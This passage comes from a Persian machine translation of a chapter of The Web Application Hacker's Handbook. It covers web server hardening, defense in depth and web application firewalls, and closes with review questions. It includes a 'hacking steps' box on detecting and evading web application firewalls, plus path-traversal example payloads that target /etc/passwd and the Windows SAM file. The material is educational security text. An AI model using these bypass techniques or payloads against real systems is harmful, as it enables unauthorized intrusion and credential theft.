+<p>هر فروشنده نرم افزار مناسبی باید به روز رسانی های امنیتی را به صورت دوره ای منتشر کند. گاهی اوقات این موارد به مسائلی می پردازد که خود فروشنده در داخل خود کشف کرده است. در موارد دیگر، مشکلات توسط یک محقق مستقل گزارش شده است که ممکن است اطلاعات را برای خودش نگه داشته باشد یا نداشته باشد. آسیب پذیری های دیگر مورد توجه فروشنده قرار می گیرد زیرا به طور فعال در طبیعت مورد سوء استفاده قرار می گیرند. اما در هر صورت، به محض انتشار یک وصله، هر مهندس معکوس شایسته می‌تواند به سرعت مشکلی را که به آن پرداخته است، مشخص کند و مهاجمان را قادر می‌سازد تا برای مشکل اکسپلویت توسعه دهند. بنابراین، هر جا که امکان پذیر باشد، اصلاحات امنیتی باید در اسرع وقت پس از در دسترس قرار گرفتن اعمال شوند.</p>
+<h3 id="sec-14-3">سخت شدن امنیتی را انجام دهید</h3>
+<p>اکثر وب سرورها دارای گزینه های قابل تنظیم متعددی هستند که عملکردهای فعال و نحوه عملکرد آن را کنترل می کنند. اگر عملکرد استفاده نشده، مانند پسوندهای ISAPI پیش‌فرض، فعال باقی بماند، در صورت کشف آسیب‌پذیری‌های جدید در آن عملکرد، سرور شما در معرض خطر بیشتر حمله قرار می‌گیرد. باید از راهنماهای سخت‌سازی مخصوص نرم‌افزاری که استفاده می‌کنید استفاده کنید، اما در اینجا چند مرحله کلی وجود دارد که باید در نظر بگیرید:</p>
+<ul><li><span class="li-text">هر گونه عملکرد داخلی را که مورد نیاز نیست غیرفعال کنید، و عملکرد باقیمانده را پیکربندی کنید تا تا حد امکان محدودتر رفتار کند، مطابق با نیازهای کسب و کار شما. این ممکن است شامل حذف پسوندهای فایل نقشه برداری شده، ماژول های وب سرور و اجزای پایگاه داده باشد. برای تسهیل این کار می توانید از ابزارهایی مانند IIS Lockdown استفاده کنید.</span></li><li><span class="li-text">اگر خود برنامه از هر گونه پسوند سرور سفارشی نوشته شده اضافی که در کد بومی توسعه یافته است، تشکیل شده است، در نظر بگیرید که آیا اینها می توانند</span></li></ul>
+<p>با استفاده از کد مدیریت شده بازنویسی شده است. اگر نمی توانند، اطمینان حاصل کنید که اعتبار ورودی اضافی توسط محیط کد مدیریت شده شما قبل از ارسال به این توابع انجام می شود.</p>
+<ul><li><span class="li-text">بسیاری از توابع و منابعی را که باید حفظ کنید، اغلب می‌توانند از مقادیر پیش‌فرضشان تغییر نام دهند تا مانع دیگری برای بهره‌برداری ایجاد کنند. حتی اگر یک مهاجم ماهر همچنان بتواند نام جدید را کشف کند، این اقدام مبهم در برابر مهاجمان کمتر ماهر و کرم‌های خودکار دفاع می‌کند.</span></li><li><span class="li-text">اصل حداقل امتیاز را در سراسر پشته فناوری اعمال کنید. به عنوان مثال، امنیت کانتینر می تواند سطح حمله ارائه شده به یک کاربر برنامه استاندارد را کاهش دهد. فرآیند وب سرور باید به گونه ای پیکربندی شود که از کمترین قدرت حساب سیستم عامل ممکن استفاده کند. در سیستم‌های مبتنی بر یونیکس، یک محیط chrooted می‌تواند برای کنترل بیشتر تأثیر هر گونه مصالحه استفاده شود.</span></li></ul>
+<h3 id="sec-14-4">نظارت بر آسیب پذیری های جدید</h3>
+<p>شخصی در سازمان شما باید برای نظارت بر منابعی مانند Bugtraq و Full Disclosure برای اطلاعیه ها و بحث در مورد آسیب پذیری های جدید در نرم افزار مورد استفاده شما منصوب شود. همچنین می‌توانید با مشترک شدن در سرویس‌های خصوصی مختلف، از آسیب‌پذیری‌های شناخته‌شده در نرم‌افزاری که هنوز به‌صورت عمومی فاش نشده‌اند، آگاه شوید. اغلب، اگر جزئیات فنی یک آسیب‌پذیری را می‌دانید، می‌توانید یک کار موثر در انتظار انتشار یک تعمیر کامل توسط فروشنده اجرا کنید.</p>
+<h3 id="sec-14-5">از دفاع در عمق استفاده کنید</h3>
+<p>همیشه باید لایه‌های حفاظتی را برای کاهش تأثیر نقض امنیت در هر جزء زیرساخت خود پیاده کنید. شما می توانید گام های مختلفی را برای کمک به بومی سازی تاثیر یک حمله موفقیت آمیز بر روی سرور وب خود بردارید. حتی در صورت مصالحه کامل، این موارد ممکن است به شما زمان کافی برای پاسخگویی به حادثه قبل از از دست دادن داده‌های قابل توجه بدهد:</p>
+<ul><li><span class="li-text">شما می توانید محدودیت هایی را بر روی قابلیت های وب سرور از سایر اجزای مستقل برنامه اعمال کنید. به عنوان مثال، حساب پایگاه داده استفاده شده توسط برنامه فقط می تواند به جداول مورد استفاده برای ذخیره گزارش های حسابرسی دسترسی INSERT داده شود. این بدان معنی است که مهاجمی که سرور وب را به خطر می اندازد نمی تواند هیچ ورودی گزارشی را که قبلا ایجاد شده است حذف کند.</span></li><li><span class="li-text">شما می توانید فیلترهای سختگیرانه ای در سطح شبکه بر روی ترافیک ورودی و خروجی وب سرور اعمال کنید.</span></li><li><span class="li-text">شما می توانید از یک سیستم تشخیص نفوذ برای شناسایی هر گونه فعالیت غیرعادی شبکه که ممکن است نشان دهنده رخنه رخ داده باشد، استفاده کنید. پس از به خطر انداختن یک وب سرور، بسیاری از مهاجمان بلافاصله اقدام به ایجاد آن می کنند</span></li></ul>
+<p>اتصال معکوس به اینترنت یا اسکن میزبان های دیگر در شبکه DMZ. یک IDS موثر شما را در زمان واقعی از این رویدادها مطلع می کند و به شما امکان می دهد اقداماتی را برای دستگیری حمله انجام دهید.</p>
+<h2 id="sec-15">فایروال های برنامه کاربردی وب</h2>
+<p>بسیاری از برنامه‌ها توسط یک مؤلفه خارجی که در همان میزبان برنامه یا در دستگاه مبتنی بر شبکه قرار دارد محافظت می‌شوند. اینها را می توان به عنوان انجام پیشگیری از نفوذ (دیوارهای آتش برنامه) یا تشخیص (مانند سیستم های تشخیص نفوذ معمولی) طبقه بندی کرد. با توجه به شباهت‌هایی که در نحوه شناسایی حملات این دستگاه‌ها وجود دارد، ما با آن‌ها به جای هم رفتار می‌کنیم. اگرچه بسیاری استدلال می کنند که داشتن اینها از هیچ چیز بهتر است، در بسیاری از موارد ممکن است احساس امنیت کاذبی را در این باور ایجاد کنند که یک لایه دفاعی اضافی به معنای بهبود خودکار وضعیت دفاعی است. چنین سیستمی بعید است که امنیت را پایین بیاورد و ممکن است بتواند یک حمله کاملاً تعریف شده مانند یک کرم اینترنتی را متوقف کند، اما در موارد دیگر ممکن است آنقدر که گاهی اوقات تصور می شود امنیت را بهبود نبخشد.</p>
+<p>فوراً می توان اشاره کرد که مگر اینکه چنین دفاعی از قوانین بسیار سفارشی شده استفاده کند، در برابر هیچ یک از آسیب پذیری های مورد بحث در فصل های 4 تا 8 محافظت نمی کند و هیچ کاربرد عملی در دفاع از نقص های بالقوه در منطق تجاری ندارد (فصل 11). آنها همچنین هیچ نقشی در دفاع در برابر برخی از حملات خاص مانند XSS مبتنی بر DOM (فصل 12) ندارند. برای آسیب‌پذیری‌های باقی‌مانده که ممکن است یک الگوی حمله بالقوه به نمایش گذاشته شود، چندین نکته اغلب مفید بودن فایروال برنامه وب را کاهش می‌دهد:</p>
+<ul><li><span class="li-text">اگر فایروال به دقت از مشخصات HTTP پیروی کند، ممکن است در مورد نحوه رسیدگی سرور برنامه به درخواست، مفروضاتی ایجاد کند. برعکس، دستگاه‌های فایروال یا IDS که منشأ خود را در لایه‌های شبکه دفاعی دارند، اغلب جزئیات برخی از روش‌های انتقال HTTP را درک نمی‌کنند.</span></li><li><span class="li-text">خود سرور برنامه ممکن است ورودی کاربر را با رمزگشایی، افزودن کاراکترهای فرار یا فیلتر کردن رشته‌های خاص در طول ارائه درخواست پس از عبور از فایروال، تغییر دهد. بسیاری از مراحل حمله توضیح داده شده در فصل های قبلی با هدف دور زدن اعتبار سنجی ورودی هستند و فایروال های لایه کاربردی می توانند در معرض حملات مشابهی قرار بگیرند.</span></li><li><span class="li-text">بسیاری از فایروال ها و IDS ها بر اساس بارهای حمله مشترک خاص، نه بر اساس بهره برداری عمومی از یک آسیب پذیری، هشدار می دهند. اگر مهاجم بتواند یک فایل دلخواه را از سیستم فایل بازیابی کند، درخواست /manager/ viewtempl?loc=/etc/passwd احتمالا مسدود می شود، در حالی که یک درخواست</span></li></ul>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">to /manager/viewtempl?loc=/var/log/syslog would not be termed an</code></pre></div>
+<p>حمله کند، حتی اگر محتویات آن برای یک مهاجم مفیدتر باشد.</p>
+<p>در سطح بالا، ما نیازی به تمایز بین فیلتر اعتبارسنجی ورودی جهانی، عامل مبتنی بر میزبان یا فایروال برنامه وب مبتنی بر شبکه نداریم. مراحل زیر برای همه به یک اندازه اعمال می شود.</p>
+<blockquote class="md-quote"><p>مراحل هک</p></blockquote>
+<blockquote class="md-quote"><p>وجود فایروال برنامه وب را می توان با استفاده از موارد زیر استنباط کرد</p></blockquote>
+<blockquote class="md-quote"><p>مراحل:</p></blockquote>
+<blockquote class="md-quote"><p>1. نام پارامتر دلخواه را با یک حمله واضح به برنامه ارسال کنید</p></blockquote>
+<blockquote class="md-quote"><p>محموله در مقدار، ایده آل در جایی که برنامه شامل</p></blockquote>
+<blockquote class="md-quote"><p>نام و/یا مقدار در پاسخ. اگر برنامه حمله را مسدود کند،</p></blockquote>
+<blockquote class="md-quote"><p>این احتمالا به دلیل یک دفاع خارجی است.</p></blockquote>
+<blockquote class="md-quote"><p>2. اگر می توان متغیری را ارسال کرد که در پاسخ سرور برگردانده می شود، زیر</p></blockquote>
+<blockquote class="md-quote"><p>طیفی از رشته‌های فازی و انواع کدگذاری‌شده را برای شناسایی رفتار انتخاب کنید</p></blockquote>
+<blockquote class="md-quote"><p>از دفاع برنامه به ورودی کاربر.</p></blockquote>
+<blockquote class="md-quote"><p>3. این رفتار را با انجام حملات مشابه بر روی متغیرهای درون تأیید کنید</p></blockquote>
+<blockquote class="md-quote"><p>برنامه</p></blockquote>
+<blockquote class="md-quote"><p>می توانید رشته های زیر را برای دور زدن یک برنامه وب امتحان کنید</p></blockquote>
+<blockquote class="md-quote"><p>فایروال:</p></blockquote>
+<blockquote class="md-quote"><p>1. برای همه رشته‌ها و درخواست‌های فازی، از رشته‌های خوش خیم برای محموله‌هایی استفاده کنید که</p></blockquote>
+<blockquote class="md-quote"><p>بعید است در یک پایگاه داده امضای استاندارد وجود داشته باشد. آوردن مثال هایی از</p></blockquote>
+<blockquote class="md-quote"><p>اینها، بنا به تعریف، ممکن نیست. اما باید از مصرف خودداری کنید</p></blockquote>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">/etc/passwd or /windows/system32/config/sam as payloads for file</code></pre></div>
+<blockquote class="md-quote"><p>بازیابی همچنین از استفاده از عباراتی مانند &lt;script&gt; در حمله XSS و</p></blockquote>
+<blockquote class="md-quote"><p>استفاده از alert() یا xss به عنوان بارهای XSS.</p></blockquote>
+<blockquote class="md-quote"><p>2. اگر درخواست خاصی مسدود شده است، سعی کنید همان پارامتر را در a ارسال کنید</p></blockquote>
+<blockquote class="md-quote"><p>مکان یا زمینه متفاوت به عنوان مثال، همان پارامتر را ارسال کنید</p></blockquote>
+<blockquote class="md-quote"><p>در URL در یک درخواست GET، در بدنه یک درخواست POST، و در داخل</p></blockquote>
+<blockquote class="md-quote"><p>URL در یک درخواست POST.</p></blockquote>
+<blockquote class="md-quote"><p>3. در ASP.NET، همچنین سعی کنید پارامتر را به عنوان یک کوکی ارسال کنید. API</p></blockquote>
+<blockquote class="md-quote"><p>Request.Params ["foo"] مقدار یک کوکی به نام foo را بازیابی می کند اگر</p></blockquote>
+<blockquote class="md-quote"><p>پارامتر foo در رشته پرس و جو یا متن پیام یافت نمی شود.</p></blockquote>
+<blockquote class="md-quote"><p>4. تمام روش های دیگر معرفی ورودی کاربر ارائه شده در را مرور کنید</p></blockquote>
+<blockquote class="md-quote"><p>فصل 4، انتخاب هر چیزی که محافظت نشده است.</p></blockquote>
+<blockquote class="md-quote"><p>5. مکان هایی را تعیین کنید که ورودی های کاربر در آنها ارسال می شود (یا می توان آنها را در آنها ارسال کرد)</p></blockquote>
+<blockquote class="md-quote"><p>قالب dard مانند سریال سازی یا رمزگذاری. اگر هیچ کدام در دسترس نیست، بسازید</p></blockquote>
+<blockquote class="md-quote"><p>رشته حمله با الحاق و/یا با پوشاندن آن در چندگانه</p></blockquote>
+<blockquote class="md-quote"><p>متغیرها (توجه داشته باشید که اگر هدف ASP.NET باشد، ممکن است بتوانید از HPP استفاده کنید</p></blockquote>
+<blockquote class="md-quote"><p>حمله را با استفاده از مشخصات چندگانه یک متغیر به هم متصل کنید.)</p></blockquote>
+<p>بسیاری از سازمان هایی که فایروال های برنامه های کاربردی وب یا IDS ها را مستقر می کنند، آنها را به طور خاص طبق روشی مانند آنچه در این بخش توضیح داده شده است، آزمایش نمی کنند. در نتیجه، اغلب ارزش استقامت در حمله به چنین وسایلی را دارد.</p>
+<h2 id="sec-16">خلاصه</h2>
+<p>مانند سایر اجزایی که یک برنامه وب روی آنها اجرا می شود، وب سرور منطقه قابل توجهی از سطح حمله را نشان می دهد که از طریق آن یک برنامه ممکن است در معرض خطر قرار گیرد. نقص در سرور برنامه اغلب می‌تواند مستقیماً امنیت برنامه را با دسترسی به فهرست‌های فهرست، کد منبع برای صفحات اجرایی، پیکربندی حساس و داده‌های زمان اجرا، و امکان دور زدن فیلترهای ورودی، تضعیف کند.</p>
+<p>به دلیل تنوع گسترده محصولات و نسخه های سرور برنامه، مکان یابی آسیب پذیری های وب سرور معمولاً مستلزم شناسایی و تحقیق است. با این حال، این حوزه ای است که در آن ابزارهای اسکن خودکار می توانند در مکان یابی سریع آسیب پذیری های شناخته شده در پیکربندی و نرم افزار سروری که به آن حمله می کنید بسیار مؤثر باشند.</p>
+<h2 id="sec-17">سوالات</h2>
+<p>پاسخ ها را می توان در http://mdsec.net/wahh یافت.</p>
+<ol><li><span class="li-text">تحت چه شرایطی یک وب سرور فهرست دایرکتوری را نمایش می دهد؟</span></li><li><span class="li-text">روش های WebDAV برای چه مواردی استفاده می شوند و چرا ممکن است خطرناک باشند؟</span></li><li><span class="li-text">چگونه می توانید از وب سروری که به عنوان یک وب پروکسی پیکربندی شده است سوء استفاده کنید؟</span></li><li><span class="li-text">Oracle PL/SQL Exclusion List چیست و چگونه می توان آن را دور زد؟</span></li><li><span class="li-text">اگر یک وب سرور اجازه دسترسی به عملکرد خود را از طریق HTTP و HTTPS می دهد، آیا استفاده از یک پروتکل نسبت به پروتکل دیگر هنگامی که در حال بررسی آسیب پذیری هستید، مزایایی دارد؟</span></li></ol>
+
+        </div>
+
+        
+        
+    <aside class="credit-box reveal" aria-label="اعتبار و یادداشت منبع">
+      <div class="credit-mark"><svg class="dna-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><rect x="3" y="4.5" width="26" height="20.5" rx="4.5" stroke="currentColor" stroke-width="2.1"/><path d="M3 10.5h26" stroke="currentColor" stroke-width="2.1"/><circle cx="7.2" cy="7.6" r="1" fill="currentColor"/><circle cx="10.6" cy="7.6" r="1" fill="currentColor"/><circle cx="17" cy="18.2" r="5.3" stroke="currentColor" stroke-width="1.7"/><path d="M11.8 18.2h10.4M17 12.9c2.6 2.8 2.6 7.8 0 10.6M17 12.9c-2.6 2.8-2.6 7.8 0 10.6" stroke="currentColor" stroke-width="1.35"/><path d="m21.2 21.8 3.6 3.6" stroke="currentColor" stroke-width="2.4" stroke-linecap="round"/></svg></div>
+      <div>
+        <span class="mini-kicker">CREDIT &amp; SOURCE NOTE / اعتبار و یادداشت منبع</span>
+        <h2>ترجمهٔ فارسی با ذکر نام نویسندگان</h2>
+        <p>نویسندگان کتاب <b lang="en" dir="ltr">Dafydd Stuttard &amp; Marcus Pinto</b> هستند. صفحهٔ دوم فایل PDF منبع می‌گوید: «این کتاب برای استفادهٔ عمومی و کاملاً رایگان منتشر شده است.» این ترجمه با ذکر نام نویسندگان و فقط برای مطالعهٔ آموزشی عرضه می‌شود؛ ادعای اجازهٔ صریح ترجمه وجود ندارد و حق نشر اثر اصلی، جلد و مطالب آن از آنِ نویسندگان و ناشر است.</p>
+        <p class="credit-en" lang="en" dir="ltr">“This book has been published for public use, completely free of charge.”</p>
+      </div>
+    </aside>
+        <nav class="pager reveal" aria-label="بخش قبلی و بعدی ترجمه"><a class="pager-link pager-prev" href="17.html"><span class="pager-dir"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg> قبلی</span><b>فصل ۱۷ · حمله به معماری برنامه</b><small lang="en" dir="ltr">Chapter 17 · Attacking Application Architecture</small></a><a class="pager-link pager-next" href="19.html"><span class="pager-dir">بعدی <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 6l-6 6 6 6"/></svg></span><b>فصل ۱۹ · یافتن آسیب‌پذیری‌ها در کد منبع</b><small lang="en" dir="ltr">Chapter 19 · Finding Vulnerabilities in Source Code</small></a></nav>
+      </article>
+    </div>
+    
+  </main>
+
+  <footer class="site-foot">
+    <div class="container foot-grid">
+      <div class="foot-brand">
+        <a class="brand" href="../index.html">
+          <span class="brand-mark"><svg class="dna-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><rect x="3" y="4.5" width="26" height="20.5" rx="4.5" stroke="currentColor" stroke-width="2.1"/><path d="M3 10.5h26" stroke="currentColor" stroke-width="2.1"/><circle cx="7.2" cy="7.6" r="1" fill="currentColor"/><circle cx="10.6" cy="7.6" r="1" fill="currentColor"/><circle cx="17" cy="18.2" r="5.3" stroke="currentColor" stroke-width="1.7"/><path d="M11.8 18.2h10.4M17 12.9c2.6 2.8 2.6 7.8 0 10.6M17 12.9c-2.6 2.8-2.6 7.8 0 10.6" stroke="currentColor" stroke-width="1.35"/><path d="m21.2 21.8 3.6 3.6" stroke="currentColor" stroke-width="2.4" stroke-linecap="round"/></svg></span>
+          <span class="brand-text"><b>راهنمای هکر برنامه‌های وب</b><small lang="en" dir="ltr">TRANSLATION &amp; STUDY GUIDE</small></span>
+        </a>
+        <p>ترجمهٔ فارسی و راهنمای مطالعهٔ کتاب <span lang="en" dir="ltr">The Web Application Hacker’s Handbook, 2nd Edition</span> نوشتهٔ <span lang="en" dir="ltr">Dafydd Stuttard &amp; Marcus Pinto</span>. صفحهٔ دوم فایل PDF منبع می‌گوید این کتاب برای استفادهٔ عمومی و کاملاً رایگان منتشر شده است؛ این ترجمه با ذکر نام نویسندگان و برای مطالعهٔ آموزشی عرضه می‌شود و حق نشر اثر اصلی از آنِ نویسندگان و ناشر است. آزمایشگاه‌ها صرفاً شبیه‌سازی مرورگری و آفلاین‌اند.</p>
+      </div>
+      <div class="foot-col">
+        <h3>مسیرهای کتاب</h3>
+        <a href="../index.html">خانهٔ کتاب</a>
+        <a href="../translation/index.html">ترجمهٔ کامل کتاب</a>
+        <a href="../index.html#roadmap">نقشهٔ راه ۵ بخش</a>
+        <a href="../labs.html">۵ آزمایشگاه تعاملی</a>
+        <a href="../resources.html">منابع و واژه‌نامه</a>
+      </div>
+      <div class="foot-col">
+        <h3>یادآوری</h3>
+        <p class="foot-note">نویسندگان کتاب <span lang="en" dir="ltr">Dafydd Stuttard</span> و <span lang="en" dir="ltr">Marcus Pinto</span> هستند. آنچه در این سایت می‌خوانی ترجمهٔ فارسی با کمک ابزارهای ترجمهٔ ماشینی است، نه اثری رسمی یا مورد تأیید نویسندگان یا ناشر. آزمایشگاه‌ها شبیه‌سازی سمت مرورگر و بدون هیچ هدف واقعی‌اند؛ تمرین واقعی فقط با مجوز و در محیط مجاز.</p>
+        <a class="foot-lib" href="../../../index.html"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> کتابخانهٔ gray-deer</a>
+      </div>
+    </div>
+    <div class="container foot-bottom">
+      <span>© ۲۰۲۶ gray-deer · ترجمهٔ فارسی برای مطالعهٔ آموزشی · یادگیری مسئولانه</span>
+      <span class="foot-signal"><i></i> OFFLINE · SAFE SIMULATIONS ONLY</span>
+    </div>
+  </footer>
+
+  <script src="../assets/js/app.js" defer></script>
+</body>
+</html>
